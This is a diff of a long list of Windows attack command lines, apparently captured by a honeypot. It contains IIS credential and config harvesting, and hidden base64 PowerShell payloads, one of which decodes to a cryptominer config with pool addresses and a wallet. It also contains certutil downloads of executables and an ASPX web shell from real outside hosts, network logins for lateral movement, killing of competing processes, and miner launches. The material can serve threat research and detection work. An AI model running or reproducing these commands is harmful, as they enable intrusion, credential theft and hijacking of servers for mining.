@@ -27,16 +27,16 @@ del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c "echo 1" > C:/Progr
 (type C:\Windows\System32\inetsrv\config\applicationHost.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (set) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (web.config) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(for /r C:\inetpub %f in (*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 wmic process get name,commandline /format:list > "%TEMP%\pg_cl.txt" 2>&1
 wmic process where "name='cmd.exe' and commandline like '%w%.cmd%'" call terminate >nul 2>&1
+(for /r C:\inetpub %f in (*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "connectionString Password PWD machineKey appSettings" C:\inetpub\*.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "Password ApiKey Secret connectionString" C:\inetpub\*.json) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (dir /s /b C:\inetpub) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Users\Public\host.exe' -WindowStyle Hidden"
-if exist C:\Users\Public\system.txt type C:\Users\Public\system.txt
 whoami
+if exist C:\Users\Public\system.txt type C:\Users\Public\system.txt
 powershell -nop -w hidden -c "$b=[IO.File]::ReadAllText('C:/ProgramData/wuauclt.dat'); iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))"
 echo IiwibGV2ZWwiOjN9LCJodHRwIjp7ImVuYWJsZWQiOnRydWUsImhvc3QiOiIxMjcuMC4wLjEiLCJwb3J0IjoxODA4MH0sImNwdSI6eyJlbmFibGVkIjp0cnVlLCJtYXgtdGhyZWFkcy1oaW50IjoxMDB9LCJyZXRyaWVzIjo1LCJyZXRyeS1wYXVzZSI6NSwicG9vbHMiOlt7InVybCI6IjEwMy43LjU1LjIzMzoxMDEyOCIsInVzZXIiOiI0M3ZicEhWQmMyaTg4ejVtZ2lBZWIySHlnTHVaZE4zM2c3MlVSclN6akV0ejZXZzVVckhOa21SaUpYZG1TMnZnU0FpdGltY0FnMUVKMzJpSHZ1djZBbTVpQ0FxN2JoZyIsInBhc3MiOiJ4Iiwia2VlcGFsaXZlIjp0cnVlfSx7InVybCI6IjIwNS4xNzIuNTguMTcwOjEwMTI4IiwidXNlciI6IjQzdmJwSFZCYzJpODh6NW1naUFlYjJIeWdMdVpkTjMzZzcyVVJyU3pqRXR6NldnNVVySE5rbVJpSlhkbVMydmdTQWl0aW1jQWcxRUozMmlIdnV2NkFtNWlDQXE3YmhnIiwicGFzcyI6IngiLCJrZWVwYWxpdmUiOnRydWV9XX0nKQppZighKEdldC1Qcm9jZXNzIHd1YXVjbHQgLUVycm9yQWN0aW9uIFNpbGVudGx5Q29udGludWUpKXsgU3RhcnQtUHJvY2VzcyAtRmlsZVBhdGggJGV4ZSAtQXJndW1lbnRMaXN0ICctYycsKEpvaW4tUGF0aCAkZCAnd3VhdWNsdC5jZmcnKSAtV29ya2luZ0RpcmVjdG9yeSAkZCAtV2luZG93U3R5bGUgSGlkZGVuIH0KdHJ5eyBbSU8uRmlsZV06 >>
 echo J0M6XFdpbmRvd3NcTWljcm9zb2Z0Lk5FVFxGcmFtZXdvcms2NFx2NC4wLjMwMzE5XFRlbXBvcmFyeSBBU1AuTkVUIEZpbGVzJycKJGxwPUpvaW4tUGF0aCAkZCAnJ3d1YXVjbHQucHMxJycKaWYoLW5vdCAoR2V0LUNpbUluc3RhbmNlIFdpbjMyX1Byb2Nlc3MgLUZpbHRlciAiTmFtZT0nJ3Bvd2Vyc2hlbGwuZXhlJyciIHwgV2hlcmUtT2JqZWN0IHsgJF8uQ29tbWFuZExpbmUgLWxpa2UgJycqd3VhdWNsdC5wczEqJycgfSkpewogIGlmKFRlc3QtUGF0aCAtTGl0ZXJhbFBhdGggJGxwKXsgU3RhcnQtUHJvY2VzcyBwb3dlcnNoZWxsIC1XaW5kb3dTdHlsZSBIaWRkZW4gLUFyZ3VtZW50TGlzdCAnJy1ub3AnJywnJy13JycsJydoaWRkZW4nJywnJy1leGVjJycsJydieXBhc3MnJywnJy1GaWxlJycsJGxwIH0KfScpCiRleGU9Sm9pbi1QYXRoICRkICd3dWF1Y2x0LmV4ZScKaWYoIShUZXN0LVBhdGggLUxpdGVyYWxQYXRoICRleGUpKXsgKE5ldy1PYmplY3QgTmV0LldlYkNsaWVudCkuRG93bmxvYWRGaWxlKCdodHRwOi8vMi4yNy4xMi44Njo4MDkwL2ZpbGUvd3VhdWNsdC5leGUnLCAkZXhlKSB9CltJTy5GaWxlXTo6V3JpdGVBbGxUZXh0KChKb2luLVBhdGggJGQgJ3d1YXVjbHQuY2ZnJyksICd7ImF1dG9zYXZlIjp0cnVlLCJsb2ciOnsiZW5hYmxlZCI6dHJ1ZSwiZmlsZSI6Ind1YXVjbHQubG9n >>
@@ -59,8 +59,8 @@ type "C:\Windows\Temp\lpe_argus-agent-x64_who.txt"
 %TEMP%\w.cmd
 del /q C:\Windows\Temp\u.b64
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAHAAdwA9AEMAbwBuAHYAZQByAHQAVABvAC0AUwBlAGMAdQByAGUAUwB0AHIAaQBuAGcAIAAnAEoAYQBzAG0AaQBuAGUASQBnAHUAYQBuAGEANAA0AD
-powershell -nop -w hidden -enc dAByAHkAewBbAEkATwAuAEYAaQBsAGUAXQA6ADoAVwByAGkAdABlAEEAbABsAEIAeQB0AGUAcwAoACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKABbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAHUALgBiADYANAAnACkAKQApAH0AYwBhAHQAYwBoAHsAfQA=
 set a=w& set b=.cmd& set F=%a%%b%& wmic process where "name='cmd.exe' and commandline like '%%F%%'" call terminate >nul 2>&1
+powershell -nop -w hidden -enc dAByAHkAewBbAEkATwAuAEYAaQBsAGUAXQA6ADoAVwByAGkAdABlAEEAbABsAEIAeQB0AGUAcwAoACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKABbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAHUALgBiADYANAAnACkAKQApAH0AYwBhAHQAYwBoAHsAfQA=
 ping -n 2 <honeypot>
 powershell.exe -NoP -EP Bypass -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoAFsARQBuAHYAaQByAG8AbgBtAGUAbgB0AF0AOgA6AEkAcwA2ADQAQgBpAHQATwBwAGUAcgBhAHQAaQBuAGcAUwB5AHMAdABlAG0ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkA
 (powershell -nop -c "ac 'C:\Windows\Temp\ps_up.b64' '<base64 blob>'") > "%TEMP%\o" 2> "%TEMP%\e" & echo NemesIISEND-9c1f >>
@@ -762,6 +762,7 @@ powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZg
 set /a 467*313&whoami
 tasklist /svc
 whoami /all
+(powershell -nop -w hidden -enc JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJABkAD0AJwBDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABNAGkAYwByAG8AcwBvAGYAdABcAEQAZQB2AGkAYwBlAFMAeQBuAGMAJwA7ACQAcAA9AEcAZQB0AC0AUAByAG8AYwBlAHMAcwAgAHMAdgBjAGgAbwBzAHQAfABXAGgAZQByAGUALQBPAGIAagBlAGMAdAB7ACQAXwAuAFAAYQB0AGgAIAAtAGUAcQAgACIAJABkAFwAcwB2AGMAaABvAHMAdAAuAGUAeABlACIAfQA7AGkAZgAoAC0AbgBvAHQAIAAkAHAAKQB7AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAiACQAZABcAHMAdgBjAGgAbwBzAHQALgBlAHgAZQAiACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcALQAtAGMAbwBuAGYAaQBnACcALAAiACQAZABcAHMAeQBuAGMALgBkAGEAdAAiACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgB9ADsAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAAMwA7ACQAcAAyAD0ARwBlAHQALQBQAHIAbwBjAGUAcwBzACAAcwB2AGMAaABvAHMAdAB8AFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0AHsAJABfAC4AUABhAHQAaAAgAC0AZQBxACAAIgAkAGQAXABzAHYAYwBoAG8AcwB0AC4AZQB4AGUAIgB9ADsAaQBmACgAJABwADIAKQB7ACcAQQBMAEkAVgBFACAAQwA9ACcAKwAoAEcAZQB0AC0AVwBtAGkATwBiAGoAZQBjAHQAIABXAGkAbgAzADIAXwBQAHIAbwBjAGUAcwBzAG8AcgApAC4ATgB1AG0AYgBlAHIATwBmAEMAbwByAGUAcwB9AGUAbABzAGUAewAnAEQARQBBAEQAJwB9AA==) > %TEMP%\o 2> %TEMP%\e & echo
 echo +C91F0QPt0EEZkGD+D90F2ZBg/gudBBIjVEGZoP4P3UKZjlBBHUESIvCw0QPt8BJg/oDfEBmQYP4XHQHZkGD+C91Mg+3QQRmg/hcdChmg/gvdCJIjUEGSTvBdBwPtwhmg/lcdBNmg/kvdA1Ig8ACSTvBdejDSIvBw8zMzMzMzMzMzMzMzMxIiVwkIFdIg+xQSIsFnwMGAEgzxEiJRCRAM9vHQgT//wAAiRpIi/qLURyLwkEjwEE7wHViiV8IuG0BAACLURBBuP8BAAD2wgFBD0TAiUcED7riCnMli0EUPQwAAKB1CrsEAAAA6dEAAAA9AwAAoHUKuwoAAADpwAAAAEiLx/bCEHQKuwMAAADpsQAAALsCAAAA6acAAAD2wgJ0BkSLSRDrBkG5/////0iDwSBIg3kYB3YDSIsJSI1UJCDooX8BAIlHCIXAdUSLXCQwuG0BAAD2wwFBuP8BAABBD0TAiUcED7rjCnMai0QkND0MAACgD4Rr////PQMAAKAPhHH///+D4xCDyyDB6wTrMMdHBP//AACD+EB3E3Qdg+gCdBiD6AF0E4P4MnQO6xGD+Ht0Bz0LAQAAdQW7AQAAAEiLx4kYSIvHSItMJEBIM8zoAYsBAEiLXCR4SIPEUF/DzMzMzMzMSIlcJAhXSIPsUEiLBT8CBgBIM8RIiUQkQDP/x0EE//8AAIk5SIvCSIN6GAdIi9l2A0iLAkG5/////0iNVCQgSIvI6Ll+AQCJQwiFwHVMi0wkMLj/AQAA9sE
 echo +EgrwUiD6AhIg/gfD4etAAAA6KlnAQCQSYP8B3Y1So0UZQIAAABJi8dIgfoAEAAAchlIg8InTYt/+Ekrx0iD6AhIg/gfD4eLAAAASYvP6G1nAQBIi1wkUEUz9v9EJEBI/8NIiVwkUEg7XCR4fQpIi3wkaOk28f//SYvFSIuMJEACAABIM8zoEWwBAEyNnCRgAgAASYtbOEmLc0hBDyhz8EmL40FfQV5BXUFcX8Po+uj//5Do9Ob//8zo7uj//5AzwEiJRCQgRTPJRTPAM9IzyehryQEAkDPASIlEJCBFM8lFM8Az0jPJ6FTJAQCQ6Lrm///MzMzMzMzMzMzMSIlcJCBVVldBVEFVQVZBV0iNrCTQ/v//SIHsMAIAAA8ptCQgAgAASIsF0uIFAEgzxEiJhRABAABMiUQkcEyL4kiJVCRIRTPARYvwRIlEJFAPV8DzD39EJGBBuAIAAABIi9FIjUwkYOjEjv//iYWQAAAASI0N1+EFAEiJjZgAAAAPKIWQAAAAZg9/hZAAAAAPtlwkWGYPbzUEZwQADx9AAEyLbCRgTYXtD4RODwAAhcAPhR0PAABJjU0gSYN9OAd2BEmLTSBJi0UwSI00QUiL/kiL1uho3f//SDvGdD4PHwAPtwhmg/lcdAZmg/kvdQlIg8ACSDvGdehIO8Z0Hg8fAEiNV/4Ptwpmg/lcdA5mg/kvdAhIi/pIO8J15Ugr90jR/g9XwA8RRWgzwEiJRXhIiYWAAAAATIvGSIvXSI1NaOhcf//
 echo +EiB+gAQAAByGEiLQfhIg8InSCvISIPpCEiD+R93IEiLyOjXsAEAM8BIiQZIiUYISIlGEEiLXCRISIPEMF7DM8BFM8lFM8BIiUQkIDPSM8noKRMCAMzMzMzMSIlcJBBWSIPsMEiLGUiL8UiF23RlSIl8JEBIi3kISDvfdBFIi8vo5TEAAEiDwyBIO99170iLDkiLVhBIi3wkQEgr0UiD4uBIgfoAEAAAchhIi0H4SIPCJ0gryEiD6QhIg/kfdyBIi8joN7ABADPASIkGSIlGCEiJRhBIi1wkSEiDxDBewzPARTPJRTPASIlEJCAz0jPJ6IkSAgDMzMzMzEBTSIPsMEiL2UiLCUiFyXRcSItTCEiLwUg7ynQSDx8Ag3gIAHVNSIPAEEg7wnXxSItTEEgr0UiD4vBIgfoAEAAAchhIi0H4SIPCJ0gryEiD6QhIg/kfdyFIi8jopK8BADPASIkDSIlDCEiJQxBIg8QwW8PoTNsCAMwzwEUzyUUzwEiJRCQgM9Izyej1EQIAzOlrMAAAzMzMzMzMzMzMzMxAU0iD7CBIi9lIi0kg6HKnAQBIi8tIg8QgW+mxMAAAzEiLCelcpwEAzMzMzMzMzMxAVkiD7DBIg3kIAEiL8XRpSIlcJEBIi1kYSIl8JEhIi3kgSDvfdBFIi8vocTAAAEiDwyBIO99170iLVhBIi04ISIt8JEhIi1wkQEjB4gVIgfoAEAAAchhIi0H4SIPCJ0gryEiD6QhIg/kfdxNIi8hIg8QwXum
@@ -833,7 +834,6 @@ echo xFhBXl9eW8NIiwNIi/dIK/BJuP////////8HSMH+BUk78A+ENwEAAEgryEiJrCSAAAAASMH5BUm
 echo zMxIiVwkCFdIg+wgSIvZQbgBAAAASIsB8EwPwQBIi0EITIsISItQCEkr0Ui/Z2ZmZmZmZmZIi8dI9+pIwfoESIvCSMHoP0gD0Ew7wnNGDx9AAEuNBIBJjQzB6KO9AABBuAEAAABIiwPwTA/BAEiLQwhMiwhIi0gISSvJSIvHSPfpSMH6BEiLwkjB6D9IA9BMO8JyvuhVxQEAuhAAAABIi8vogNMBADPASItcJDBIg8QgX8PMzMzMzMzMzMzMzMzMzMxMi9xBVkFXSIHsmAAAAEiLBYtPBgBIM8RIiUQkaEgr0UyL8Ui4Z2ZmZmZmZmZI9+pIi8pIwfkESIvBSMHoP0gDyEyL+UiJTCQwSdH/TYX/D47ZAQAASYlbGEiNQf9JiWvoSYlz4EmJe9hIiUQkOE2JY9BNiWvITIvoSdH9So0EvQMAAABJA8dJjSzGDxBFwEiNbdgzwA8QTfhJ/89IiUX4SMdFAAcAAABNi8dmiUXoSYv3TItlCEyJZCRgDxFEJEAPEUwkUE07/X1VZg8fRAAASI0UNkiNBJJJjQzGSYtExnBIOUFISBvASI1wAkgD8kiNBLZJjTzGS40EgEiL10mNHMZIi8votiQAAEiLRyBMi8ZIiUMgSTv1fLZIi0wkME07xXUu9sEBdSlIjQSJSY08xkuNBIBJjRzGSIvLSI1X2Oh7JAAASItH+EyLRCQ4SIlDIE07+H1CZg8fhAAAAAAASY1Y/0jR+0iNBJtNOWTGIEmNNMZ2I0uNBIBIi9Z
 echo zMzMzEiJXCQISIlsJBBIiXQkGFdIg+wwSIvxSYv4SIvKSIvaM+3oCRgDAEyLyEyLwzPSSIvP6MnuAABIi1wkQA9XwA8RBkiJbhBIiW4YDxAADxEGDxBIEA8RThBIiWgQZokoSItsJEhIx0AYBwAAAEiLxkiLdCRQSIPEMF/DzMzMzMzMSIlcJBBXSIPsYEiLBU9kBgBIM8RIiUQkWEiL2TP/D1fADxFEJDhIiXwkSEiJfCRQTItCCEiLEkiNTCQ46L8BAACQSI1UJDhIi8vo4T0AAEiL2EiLVCRQSIP6B3Y2SI0UVQIAAABMi0QkOEmLyEiB+gAQAAByFUiDwidNi0D4SSvISIPpCEiD+R93I0mLyOiR5wEASIvDSItMJFhIM8zoXewBAEiLXCR4SIPEYF/DSIl8JCBFM8lFM8Az0jPJ6OJJAgDMzMzMzMzMzMzMzMzMzEiD7DhIhcl1BzPASIPEOMNIgfkAEAAAcipIjUEnSDvBdipIi8jo7uYBAEiLyEiFwHQgSIPAJ0iD4OBIiUj4SIPEOMNIg8Q46czmAQDo72YAAMxFM8lIx0QkIAAAAABFM8Az0jPJ6GpJAgDMzMzMzMxIiWwkEEiJdCQYSIl8JCBBVkiD7CBIvf////////9/SYv4TIvySIvxTDvFD4eBAAAASYP4D3cXTIlBEEjHQRgPAAAA6KgCBADGBDcA605Ii8dIiVwkMEiDyA9IO8V3D7kWAAAASIvoSDvBSA9C6UiNTQHoGf///0yLx0i
 echo zMzMzMzMzMzMzMzMSIsJ6dSdAQDMzMzMzMzMzEiLEUiF0nQISItBCEiJQgjDzMzMzMzMzMzMzMzMzMzMSI0F0WEEAEiJAUiDwQjp2cMBAMzMzMzMzMzMzMzMzMxIg8Eg6RcvAADMzMzMzMzMSIlcJAhXSIPsMEiL+kiL2Ug7ynRpSItRGEiD+gd2MUiLCUiNFFUCAAAASIH6ABAAAHIYSItB+EiDwidIK8hIg+kISIP5H3dESIvI6FStAQBIx0MYBwAAADPASIlDEGaJAw8QBw8RAw8QTxAPEUsQSIlHEEjHRxgHAAAAZokHSIvDSItcJEBIg8QwX8MzwEUzyUUzwEiJRCQgM9IzyeiCDwIAzMzMzMzMzMzMzMzMzMxIiVwkEEiJTCQIV0iB7IAAAABJi/hIi9nHhCSgAAAAAQAAAE2LSBBJg3gYB3YDTYsAS40ECU2FyQ+E+QAAAEiD4P5Ig/gEfBRBiwCD4N8tQQA6AIP4Gg+C2wAAAEEPtwBmg/hcD4TNAAAAZoP4Lw+EwwAAAEiLShBIg3oYB3YDSIsSSIP5Ag+FhgAAAIsCg+DfLUEAOgCD+BpzfDLAD1fADxEDRTPSTIlTEEjHQxgHAAAAZkSJE8eEJKAAAAABAAAASIlUJCBIiUwkKIhEJDBMiUQkOEyJTCRADxBEJCAPKUQkUA8QTCQwDylMJGDyDxBEJEDyDxFEJHAPttBIA9FJA9FMjUQkUEiLy+jx5f//kOtCSIXJdIQPt0RK/maD+FwPhHX
-(powershell -nop -w hidden -enc JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJABkAD0AJwBDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABNAGkAYwByAG8AcwBvAGYAdABcAEQAZQB2AGkAYwBlAFMAeQBuAGMAJwA7ACQAcAA9AEcAZQB0AC0AUAByAG8AYwBlAHMAcwAgAHMAdgBjAGgAbwBzAHQAfABXAGgAZQByAGUALQBPAGIAagBlAGMAdAB7ACQAXwAuAFAAYQB0AGgAIAAtAGUAcQAgACIAJABkAFwAcwB2AGMAaABvAHMAdAAuAGUAeABlACIAfQA7AGkAZgAoAC0AbgBvAHQAIAAkAHAAKQB7AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAiACQAZABcAHMAdgBjAGgAbwBzAHQALgBlAHgAZQAiACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcALQAtAGMAbwBuAGYAaQBnACcALAAiACQAZABcAHMAeQBuAGMALgBkAGEAdAAiACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgB9ADsAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAAMwA7ACQAcAAyAD0ARwBlAHQALQBQAHIAbwBjAGUAcwBzACAAcwB2AGMAaABvAHMAdAB8AFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0AHsAJABfAC4AUABhAHQAaAAgAC0AZQBxACAAIgAkAGQAXABzAHYAYwBoAG8AcwB0AC4AZQB4AGUAIgB9ADsAaQBmACgAJABwADIAKQB7ACcAQQBMAEkAVgBFACAAQwA9ACcAKwAoAEcAZQB0AC0AVwBtAGkATwBiAGoAZQBjAHQAIABXAGkAbgAzADIAXwBQAHIAbwBjAGUAcwBzAG8AcgApAC4ATgB1AG0AYgBlAHIATwBmAEMAbwByAGUAcwB9AGUAbABzAGUAewAnAEQARQBBAEQAJwB9AA==) > %TEMP%\o 2> %TEMP%\e & echo
 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==>>C:\Windows\Temp\u.b64
 echo RC=%errorlevel%
 net use \\DEN-JMP-01\C$ /user:<honeypot>\svcbackup "<canary>"
@@ -1522,6 +1522,7 @@ start "" /b "%TEMP%\w9c5ff.cmd"
 taskkill /F /PID 11344 >nul 2>&1
 taskkill /F /PID 11480 >nul 2>&1
 taskkill /F /PID 7476 >nul 2>&1
+taskkill /F /PID 9136 >nul 2>&1
 taskkill /F /PID 9820 >nul 2>&1
 taskkill /f /im dt_mcb.exe 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 taskkill /f /im w02e4c.exe >nul 2>&1
@@ -1529,6 +1530,7 @@ taskkill /f /im w053db.exe >nul 2>&1
 taskkill /f /im w05689.exe >nul 2>&1
 taskkill /f /im w0c25d.exe >nul 2>&1
 taskkill /f /im w0e0ac.exe >nul 2>&1
+taskkill /f /im w22894.exe >nul 2>&1
 taskkill /f /im w27a89.exe >nul 2>&1
 taskkill /f /im w2d78f.exe >nul 2>&1
 taskkill /f /im w3a3c1.exe >nul 2>&1
@@ -1621,6 +1623,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w245fd.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w246ae.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w255fc.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2628c.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w26502.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w267f1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w26f7b.cmd"
@@ -1753,6 +1756,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc34f7.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc3eb7.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc44e2.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wc587b.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wcd30f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd2c48.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd406b.cmd"
@@ -6062,6 +6066,7 @@ certutil -urlcache -split -f http://194.165.16.21/xfer/ping.txt C:\Windows\Temp\
 certutil -urlcache -split -f http://203.194.113.6:18099/s.aspx C:\Windows\Temp\w.aspx
 certutil -urlcache -split -f http://92.255.247.17/images/SyncHost.exe C:\Windows\Temp\SyncHost.exe
 certutil -urlcache -split -f https://nrastar.com/sys/SyncHost.exe C:\Windows\Temp\SyncHost.exe
+certutil.exe -urlcache http://47.111.118.189/x \ProgramData\Microsoft\DeviceSync\svchost.exe
 cmd /c >>C:\Windows\Temp\n3.b64 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 cmd /c echo <honeypot> > C:\Windows\Temp\pubip.txt
 cmd /c echo http://54.227.207.17/images/abc.txt > C:\Windows\Temp\sources.txt
@@ -8437,7 +8442,6 @@ taskkill /F /PID 8228 >nul 2>&1
 taskkill /F /PID 8576 >nul 2>&1
 taskkill /F /PID 8596 >nul 2>&1
 taskkill /F /PID 9000 >nul 2>&1
-taskkill /F /PID 9136 >nul 2>&1
 taskkill /F /PID 9348 >nul 2>&1
 taskkill /F /PID 9404 >nul 2>&1
 taskkill /F /PID 9496 >nul 2>&1
@@ -8457,6 +8461,7 @@ taskkill /f /im w07258.exe >nul 2>&1
 taskkill /f /im w088b0.exe >nul 2>&1
 taskkill /f /im w08a65.exe >nul 2>&1
 taskkill /f /im w08d5c.exe >nul 2>&1
+taskkill /f /im w0b07e.exe >nul 2>&1
 taskkill /f /im w0bc54.exe >nul 2>&1
 taskkill /f /im w0dbcd.exe >nul 2>&1
 taskkill /f /im w0e6c6.exe >nul 2>&1
@@ -8483,10 +8488,10 @@ taskkill /f /im w1e923.exe >nul 2>&1
 taskkill /f /im w209e9.exe >nul 2>&1
 taskkill /f /im w212cb.exe >nul 2>&1
 taskkill /f /im w21bfa.exe >nul 2>&1
-taskkill /f /im w22894.exe >nul 2>&1
 taskkill /f /im w228c3.exe >nul 2>&1
 taskkill /f /im w23290.exe >nul 2>&1
 taskkill /f /im w246ae.exe >nul 2>&1
+taskkill /f /im w2628c.exe >nul 2>&1
 taskkill /f /im w267f1.exe >nul 2>&1
 taskkill /f /im w26923.exe >nul 2>&1
 taskkill /f /im w26ae1.exe >nul 2>&1
@@ -8608,6 +8613,7 @@ taskkill /f /im wbffbb.exe >nul 2>&1
 taskkill /f /im wc1ceb.exe >nul 2>&1
 taskkill /f /im wc3eb7.exe >nul 2>&1
 taskkill /f /im wc44e2.exe >nul 2>&1
+taskkill /f /im wc587b.exe >nul 2>&1
 taskkill /f /im wc7884.exe >nul 2>&1
 taskkill /f /im wc7d27.exe >nul 2>&1
 taskkill /f /im wccb63.exe >nul 2>&1
@@ -8833,6 +8839,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4eb9e.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4f0f9.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4f808.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4fd0d.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w50bd6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w50faf.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w514fd.cmd"
@@ -9722,6 +9729,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w24787.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w255fc.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w25c01.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
